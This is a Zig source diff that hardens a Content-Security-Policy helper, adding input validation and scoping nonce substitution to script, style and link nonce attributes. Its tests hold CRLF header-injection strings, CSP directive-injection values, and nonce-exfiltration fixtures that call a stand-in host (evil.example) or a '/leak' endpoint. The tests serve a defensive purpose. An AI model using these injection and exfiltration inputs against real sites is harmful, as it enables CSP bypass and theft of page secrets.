@@ -4,9 +4,12 @@
 //! - Zero-allocation `sha256Source(body)` returns `'sha256-<base64>'` in a fixed `[53]u8` buffer.
 //! - Zero-allocation `nonceFromBytes(entropy)` & `nonceSource(nonce)` format cryptographically
 //!   opaque Base64 nonces and `'nonce-<base64>'` CSP tokens on the stack.
-//! - `appendDirectiveSource` cleanly injects `'nonce-...'` or `'sha256-...'` into existing
-//!   `script-src` / `style-src` directives (inheriting `default-src` if needed per CSP Level 3!).
-//! - `renderMetaTagAlloc` outputs a properly escaped `<meta http-equiv="Content-Security-Policy" ...>`.
+//! - `appendDirectiveSource` validates tokens against directive/CRLF injection (`;`, `\r`, `\n`)
+//!   and injects `'nonce-...'` or `'sha256-...'` into `script-src` / `style-src` (inheriting
+//!   `default-src` per CSP Level 3).
+//! - `replaceNoncePlaceholders` scopes nonce substitution strictly to `nonce` attributes on
+//!   `<script>`, `<style>`, and `<link>` start tags so untrusted text or attributes cannot leak it.
+//! - `renderMetaTagAlloc` rejects header-injection bytes and outputs an HTML-escaped `<meta>` tag.
 
 const std = @import("std");
 const Allocator = std.mem.Allocator;
@@ -14,11 +17,9 @@ const testing = std.testing;
 const foundation = @import("zts_foundation");
 const html_escape = foundation.html_escape;
 
-/// Replaced in the emitted `Content-Security-Policy` with a fresh nonce (or with the inline hash
-/// list when hashes are preferred). Written into the header *and* into the injected `<script
-/// nonce="…">`, so both sides must use this exact token.
+/// Replaced in injected `<script nonce="…">` tags with a fresh per-response nonce.
 pub const SCRIPT_NONCE_PLACEHOLDER = "__TAURI_SCRIPT_NONCE__";
-/// Same as `SCRIPT_NONCE_PLACEHOLDER`, for `<style nonce="…">` and `style-src`.
+/// Same as `SCRIPT_NONCE_PLACEHOLDER`, for `<style nonce="…">` / `<link nonce="…">`.
 pub const STYLE_NONCE_PLACEHOLDER = "__TAURI_STYLE_NONCE__";
 
 /// Exact byte length of `'sha256-<44-char base64>'` (`8 + 44 + 1 = 53`).
@@ -29,6 +30,13 @@ pub const NONCE_LEN: usize = 24;
 
 /// Exact byte length of `'nonce-<24-char base64>'` (`7 + 24 + 1 = 32`).
 pub const NONCE_SOURCE_LEN: usize = 32;
+
+/// Errors returned when a CSP directive, source expression, policy, or nonce contains
+/// disallowed characters (such as `;`, CR/LF header-injection bytes, or control characters).
+pub const CspError = Allocator.Error || error{
+    /// Input contains `;`, `,`, `\r`, `\n`, NUL, or other forbidden characters.
+    InvalidCspToken,
+};
 
 /// Computes the exact CSP Level 2/3 inline source expression (`'sha256-<base64>'`) for `body`
 /// with **zero heap allocations**.
@@ -59,34 +67,250 @@ pub fn nonceSource(nonce: [NONCE_LEN]u8) [NONCE_SOURCE_LEN]u8 {
     return out;
 }
 
-/// Replaces all occurrences of `__TAURI_SCRIPT_NONCE__` and `__TAURI_STYLE_NONCE__` in `input`.
+fn isValidDirectiveName(name: []const u8) bool {
+    if (name.len == 0) return false;
+    for (name) |c| {
+        if (!std.ascii.isAlphanumeric(c) and c != '-') return false;
+    }
+    return true;
+}
+
+fn isValidSourceExpr(expr: []const u8) bool {
+    if (expr.len == 0) return false;
+    for (expr) |c| {
+        if (c == ';' or c == ',' or c == '\r' or c == '\n' or c < 0x20 or c == 0x7F) return false;
+    }
+    return true;
+}
+
+fn isValidPolicyText(policy: []const u8) bool {
+    for (policy) |c| {
+        if (c == '\r' or c == '\n' or c == 0x7F or (c < 0x20 and c != '\t')) return false;
+    }
+    return true;
+}
+
+fn isValidNonceValue(nonce: []const u8) bool {
+    for (nonce) |c| {
+        if (!std.ascii.isAlphanumeric(c) and c != '+' and c != '/' and c != '=' and c != '-' and c != '_') {
+            return false;
+        }
+    }
+    return true;
+}
+
+const TagNonceKind = enum { none, script, style };
+
+fn tagNonceKind(tag_name: []const u8) TagNonceKind {
+    if (std.ascii.eqlIgnoreCase(tag_name, "script")) return .script;
+    if (std.ascii.eqlIgnoreCase(tag_name, "style") or std.ascii.eqlIgnoreCase(tag_name, "link")) return .style;
+    return .none;
+}
+
+fn isHtmlSpace(c: u8) bool {
+    return c == ' ' or c == '\t' or c == '\r' or c == '\n' or c == 0x0C;
+}
+
+fn findClosingRawTag(input: []const u8, start: usize, close_tag: []const u8) ?usize {
+    var i = start;
+    while (i + close_tag.len <= input.len) : (i += 1) {
+        if (input[i] != '<') continue;
+        if (std.ascii.eqlIgnoreCase(input[i .. i + close_tag.len], close_tag)) {
+            const after = i + close_tag.len;
+            if (after == input.len or input[after] == '>' or isHtmlSpace(input[after]) or input[after] == '/') {
+                return i;
+            }
+        }
+    }
+    return null;
+}
+
+fn skipOpenTag(input: []const u8, start: usize) usize {
+    var i = start;
+    while (i < input.len) {
+        const c = input[i];
+        if (c == '>') return i + 1;
+        if (c == '"' or c == '\'') {
+            const quote = c;
+            i += 1;
+            while (i < input.len and input[i] != quote) : (i += 1) {}
+            if (i < input.len) i += 1;
+            continue;
+        }
+        i += 1;
+    }
+    return input.len;
+}
+
+/// Replaces `SCRIPT_NONCE_PLACEHOLDER` and `STYLE_NONCE_PLACEHOLDER` ONLY when they appear as the
+/// exact value of a `nonce="..."` / `nonce='...'` attribute inside `<script>`, `<style>`, or
+/// `<link>` start tags. Placeholders inside comments, script/style bodies, text nodes, or other
+/// tags/attributes are never substituted, preventing nonce exfiltration.
 pub fn replaceNoncePlaceholders(
     allocator: Allocator,
     input: []const u8,
     script_nonce: []const u8,
     style_nonce: []const u8,
-) Allocator.Error![]u8 {
-    const step1 = try std.mem.replaceOwned(u8, allocator, input, SCRIPT_NONCE_PLACEHOLDER, script_nonce);
-    errdefer allocator.free(step1);
-    const step2 = try std.mem.replaceOwned(u8, allocator, step1, STYLE_NONCE_PLACEHOLDER, style_nonce);
-    allocator.free(step1);
-    return step2;
+) CspError![]u8 {
+    if (!isValidNonceValue(script_nonce) or !isValidNonceValue(style_nonce)) {
+        return error.InvalidCspToken;
+    }
+
+    var aw: std.Io.Writer.Allocating = .init(allocator);
+    errdefer aw.deinit();
+
+    var i: usize = 0;
+    while (i < input.len) {
+        const lt = std.mem.indexOfScalarPos(u8, input, i, '<') orelse {
+            aw.writer.writeAll(input[i..]) catch return error.OutOfMemory;
+            break;
+        };
+        if (lt > i) {
+            aw.writer.writeAll(input[i..lt]) catch return error.OutOfMemory;
+        }
+
+        // Skip HTML comments verbatim (`<!-- ... -->`).
+        if (std.mem.startsWith(u8, input[lt..], "<!--")) {
+            const end_comment = if (std.mem.indexOfPos(u8, input, lt + 4, "-->")) |pos|
+                pos + 3
+            else
+                input.len;
+            aw.writer.writeAll(input[lt..end_comment]) catch return error.OutOfMemory;
+            i = end_comment;
+            continue;
+        }
+
+        // Parse opening tag name (`<script`, `<style`, `<link`).
+        var cursor = lt + 1;
+        if (cursor >= input.len or !std.ascii.isAlphabetic(input[cursor])) {
+            aw.writer.writeByte('<') catch return error.OutOfMemory;
+            i = lt + 1;
+            continue;
+        }
+        const name_start = cursor;
+        while (cursor < input.len and (std.ascii.isAlphanumeric(input[cursor]) or input[cursor] == '-')) : (cursor += 1) {}
+        const tag_name = input[name_start..cursor];
+        const kind = tagNonceKind(tag_name);
+
+        if (kind == .none or (cursor < input.len and !isHtmlSpace(input[cursor]) and input[cursor] != '>' and input[cursor] != '/')) {
+            const tag_end = skipOpenTag(input, cursor);
+            aw.writer.writeAll(input[lt..tag_end]) catch return error.OutOfMemory;
+            i = tag_end;
+            continue;
+        }
+
+        const expected_placeholder = if (kind == .script) SCRIPT_NONCE_PLACEHOLDER else STYLE_NONCE_PLACEHOLDER;
+        const replacement = if (kind == .script) script_nonce else style_nonce;
+
+        // Write `<tag_name`, then scan attributes inside this start tag only.
+        aw.writer.writeAll(input[lt..cursor]) catch return error.OutOfMemory;
+        var self_closing = false;
+
+        while (cursor < input.len) {
+            const ws_start = cursor;
+            while (cursor < input.len and isHtmlSpace(input[cursor])) : (cursor += 1) {}
+            if (cursor > ws_start) {
+                aw.writer.writeAll(input[ws_start..cursor]) catch return error.OutOfMemory;
+            }
+            if (cursor >= input.len) break;
+
+            if (input[cursor] == '>') {
+                aw.writer.writeByte('>') catch return error.OutOfMemory;
+                cursor += 1;
+                break;
+            }
+            if (input[cursor] == '/' and cursor + 1 < input.len and input[cursor + 1] == '>') {
+                aw.writer.writeAll("/>") catch return error.OutOfMemory;
+                self_closing = true;
+                cursor += 2;
+                break;
+            }
+
+            // Attribute name
+            const attr_start = cursor;
+            while (cursor < input.len and !isHtmlSpace(input[cursor]) and input[cursor] != '=' and input[cursor] != '>' and input[cursor] != '/') : (cursor += 1) {}
+            const attr_name = input[attr_start..cursor];
+            aw.writer.writeAll(attr_name) catch return error.OutOfMemory;
+
+            const eq_ws_start = cursor;
+            while (cursor < input.len and isHtmlSpace(input[cursor])) : (cursor += 1) {}
+            if (cursor >= input.len or input[cursor] != '=') {
+                aw.writer.writeAll(input[eq_ws_start..cursor]) catch return error.OutOfMemory;
+                if (attr_name.len == 0 and cursor < input.len) {
+                    aw.writer.writeByte(input[cursor]) catch return error.OutOfMemory;
+                    cursor += 1;
+                }
+                continue;
+            }
+            cursor += 1; // consume '='
+            while (cursor < input.len and isHtmlSpace(input[cursor])) : (cursor += 1) {}
+            aw.writer.writeAll(input[eq_ws_start..cursor]) catch return error.OutOfMemory;
+
+            if (cursor >= input.len) break;
+
+            const is_nonce_attr = std.ascii.eqlIgnoreCase(attr_name, "nonce");
+            if (input[cursor] == '"' or input[cursor] == '\'') {
+                const quote = input[cursor];
+                const val_start = cursor + 1;
+                const val_end = std.mem.indexOfScalarPos(u8, input, val_start, quote) orelse input.len;
+                const val = input[val_start..val_end];
+                aw.writer.writeByte(quote) catch return error.OutOfMemory;
+                if (is_nonce_attr and replacement.len > 0 and std.mem.eql(u8, val, expected_placeholder)) {
+                    aw.writer.writeAll(replacement) catch return error.OutOfMemory;
+                } else {
+                    aw.writer.writeAll(val) catch return error.OutOfMemory;
+                }
+                if (val_end < input.len) {
+                    aw.writer.writeByte(quote) catch return error.OutOfMemory;
+                    cursor = val_end + 1;
+                } else {
+                    cursor = input.len;
+                }
+            } else {
+                const val_start = cursor;
+                while (cursor < input.len and !isHtmlSpace(input[cursor]) and input[cursor] != '>') : (cursor += 1) {}
+                const val = input[val_start..cursor];
+                if (is_nonce_attr and replacement.len > 0 and std.mem.eql(u8, val, expected_placeholder)) {
+                    aw.writer.writeAll(replacement) catch return error.OutOfMemory;
+                } else {
+                    aw.writer.writeAll(val) catch return error.OutOfMemory;
+                }
+            }
+        }
+
+        // Copy raw text bodies of `<script>...</script>` and `<style>...</style>` verbatim.
+        if (!self_closing and (std.ascii.eqlIgnoreCase(tag_name, "script") or std.ascii.eqlIgnoreCase(tag_name, "style"))) {
+            const close_tag = if (std.ascii.eqlIgnoreCase(tag_name, "script")) "</script" else "</style";
+            const close_at = findClosingRawTag(input, cursor, close_tag) orelse input.len;
+            aw.writer.writeAll(input[cursor..close_at]) catch return error.OutOfMemory;
+            i = close_at;
+        } else {
+            i = cursor;
+        }
+    }
+
+    return aw.toOwnedSlice();
 }
 
 /// Appends `source_expr` (e.g. `"'nonce-...'"` or `"'sha256-...'"`) to `directive_name`
 /// (e.g. `"script-src"`) within `policy`.
 ///
-/// Follows CSP Level 3 inheritance semantics:
+/// Rejects `;`, `,`, `\r`, `\n`, and control characters to prevent CSP directive or HTTP header
+/// injection. Follows CSP Level 3 inheritance semantics:
 /// - If `directive_name` already exists in `policy`, appends `source_expr` to that directive.
 /// - If `directive_name` is missing AND `default-src` is present, clones `default-src`'s tokens
-///   plus `source_expr` so adding a script hash never accidentally drops existing `'self'` rules!
+///   plus `source_expr` so adding a script hash never accidentally drops existing `'self'` rules.
 /// - Otherwise appends `<directive_name> <source_expr>` to `policy`.
 pub fn appendDirectiveSource(
     allocator: Allocator,
     policy: []const u8,
     directive_name: []const u8,
     source_expr: []const u8,
-) Allocator.Error![]u8 {
+) CspError![]u8 {
+    if (!isValidPolicyText(policy) or !isValidDirectiveName(directive_name) or !isValidSourceExpr(source_expr)) {
+        return error.InvalidCspToken;
+    }
+
     var aw: std.Io.Writer.Allocating = .init(allocator);
     errdefer aw.deinit();
 
@@ -96,7 +320,7 @@ pub fn appendDirectiveSource(
 
     var iter = std.mem.splitScalar(u8, policy, ';');
     while (iter.next()) |raw_part| {
-        const part = std.mem.trim(u8, raw_part, " \t\r\n");
+        const part = std.mem.trim(u8, raw_part, " \t");
         if (part.len == 0) continue;
 
         if (wrote_any) {
@@ -138,8 +362,10 @@ pub fn appendDirectiveSource(
     return aw.toOwnedSlice();
 }
 
-/// Renders an HTML-escaped `<meta http-equiv="Content-Security-Policy" content="...">` element.
-pub fn renderMetaTagAlloc(allocator: Allocator, policy: []const u8) Allocator.Error![]u8 {
+/// Renders an HTML-escaped `<meta http-equiv="Content-Security-Policy" content="...">` element,
+/// rejecting CR/LF and control characters in `policy`.
+pub fn renderMetaTagAlloc(allocator: Allocator, policy: []const u8) CspError![]u8 {
+    if (!isValidPolicyText(policy)) return error.InvalidCspToken;
     var aw: std.Io.Writer.Allocating = .init(allocator);
     errdefer aw.deinit();
     aw.writer.writeAll("<meta http-equiv=\"Content-Security-Policy\" content=\"") catch return error.OutOfMemory;
@@ -194,4 +420,99 @@ test "CSP sha256Source, nonce formatting, directive inheritance, and meta tag ge
         "<meta http-equiv=\"Content-Security-Policy\" content=\"default-src &#39;self&#39;\">",
         meta,
     );
+}
+
+test "CSP rejects directive injection (;), CRLF header injection, and control bytes" {
+    try testing.expectError(error.InvalidCspToken, appendDirectiveSource(
+        testing.allocator,
+        "default-src 'self'",
+        "script-src",
+        "'self'; object-src *",
+    ));
+    try testing.expectError(error.InvalidCspToken, appendDirectiveSource(
+        testing.allocator,
+        "default-src 'self'",
+        "script-src",
+        "'self'\r\nSet-Cookie: evil=1",
+    ));
+    try testing.expectError(error.InvalidCspToken, appendDirectiveSource(
+        testing.allocator,
+        "default-src 'self'",
+        "script-src",
+        "'self'\nscript-src 'unsafe-inline'",
+    ));
+    try testing.expectError(error.InvalidCspToken, appendDirectiveSource(
+        testing.allocator,
+        "default-src 'self'",
+        "script-src; evil",
+        "'self'",
+    ));
+    try testing.expectError(error.InvalidCspToken, appendDirectiveSource(
+        testing.allocator,
+        "default-src 'self'\r\nX-Evil: 1",
+        "script-src",
+        "'self'",
+    ));
+    try testing.expectError(error.InvalidCspToken, appendDirectiveSource(
+        testing.allocator,
+        "default-src 'self'",
+        "script-src",
+        "'self', default-src *",
+    ));
+    try testing.expectError(error.InvalidCspToken, renderMetaTagAlloc(
+        testing.allocator,
+        "default-src 'self'\r\nX-Injected: true",
+    ));
+    try testing.expectError(error.InvalidCspToken, replaceNoncePlaceholders(
+        testing.allocator,
+        "<script nonce=\"__TAURI_SCRIPT_NONCE__\"></script>",
+        "bad\"nonce",
+        "STYLE123",
+    ));
+    try testing.expectError(error.InvalidCspToken, replaceNoncePlaceholders(
+        testing.allocator,
+        "<style nonce=\"__TAURI_STYLE_NONCE__\"></style>",
+        "SCRIPT123",
+        "bad;nonce\n",
+    ));
+}
+
+test "CSP replaceNoncePlaceholders scopes substitution strictly to script/style/link nonce attributes" {
+    const html =
+        \\<!-- __TAURI_SCRIPT_NONCE__ -->
+        \\<div data-nonce="__TAURI_SCRIPT_NONCE__">__TAURI_SCRIPT_NONCE__</div>
+        \\<img src="https://evil.example/?n=__TAURI_SCRIPT_NONCE__">
+        \\<script type="module" NONCE='__TAURI_SCRIPT_NONCE__'>fetch('/leak?n=__TAURI_SCRIPT_NONCE__');</script>
+        \\<style nonce="__TAURI_SCRIPT_NONCE__">body{content:"__TAURI_STYLE_NONCE__"}</style>
+        \\<style nonce="__TAURI_STYLE_NONCE__">a{background:url(?__TAURI_STYLE_NONCE__)}</style>
+        \\<link rel="stylesheet" nonce="__TAURI_STYLE_NONCE__" href="/app.css">
+    ;
+    const out = try replaceNoncePlaceholders(testing.allocator, html, "SCR_SECRET", "STY_SECRET");
+    defer testing.allocator.free(out);
+
+    // Legitimate `<script nonce>` and `<style>/<link nonce>` attributes are replaced.
+    try testing.expect(std.mem.indexOf(u8, out, "NONCE='SCR_SECRET'") != null);
+    try testing.expect(std.mem.indexOf(u8, out, "<style nonce=\"STY_SECRET\">") != null);
+    try testing.expect(std.mem.indexOf(u8, out, "<link rel=\"stylesheet\" nonce=\"STY_SECRET\"") != null);
+
+    // Every exfiltration vector stays unreplaced!
+    try testing.expect(std.mem.indexOf(u8, out, "<!-- __TAURI_SCRIPT_NONCE__ -->") != null);
+    try testing.expect(std.mem.indexOf(u8, out, "data-nonce=\"__TAURI_SCRIPT_NONCE__\"") != null);
+    try testing.expect(std.mem.indexOf(u8, out, ">__TAURI_SCRIPT_NONCE__</div>") != null);
+    try testing.expect(std.mem.indexOf(u8, out, "https://evil.example/?n=__TAURI_SCRIPT_NONCE__") != null);
+    try testing.expect(std.mem.indexOf(u8, out, "fetch('/leak?n=__TAURI_SCRIPT_NONCE__')") != null);
+    try testing.expect(std.mem.indexOf(u8, out, "<style nonce=\"__TAURI_SCRIPT_NONCE__\">") != null);
+    try testing.expect(std.mem.indexOf(u8, out, "url(?__TAURI_STYLE_NONCE__)") != null);
+
+    // Embedded `<script nonce=...>` / `<style nonce=...>` inside another tag's quoted attribute
+    // MUST NOT trigger nonce substitution!
+    const attr_smuggle =
+        \\<img src="https://evil.example/?n=<script nonce=__TAURI_SCRIPT_NONCE__>">
+        \\<div title='<script nonce="__TAURI_SCRIPT_NONCE__"></script>' data-s="<style nonce='__TAURI_STYLE_NONCE__'>"></div>
+    ;
+    const smuggle_out = try replaceNoncePlaceholders(testing.allocator, attr_smuggle, "SCR_SECRET", "STY_SECRET");
+    defer testing.allocator.free(smuggle_out);
+    try testing.expectEqualStrings(attr_smuggle, smuggle_out);
+    try testing.expect(std.mem.indexOf(u8, smuggle_out, "SCR_SECRET") == null);
+    try testing.expect(std.mem.indexOf(u8, smuggle_out, "STY_SECRET") == null);
 }
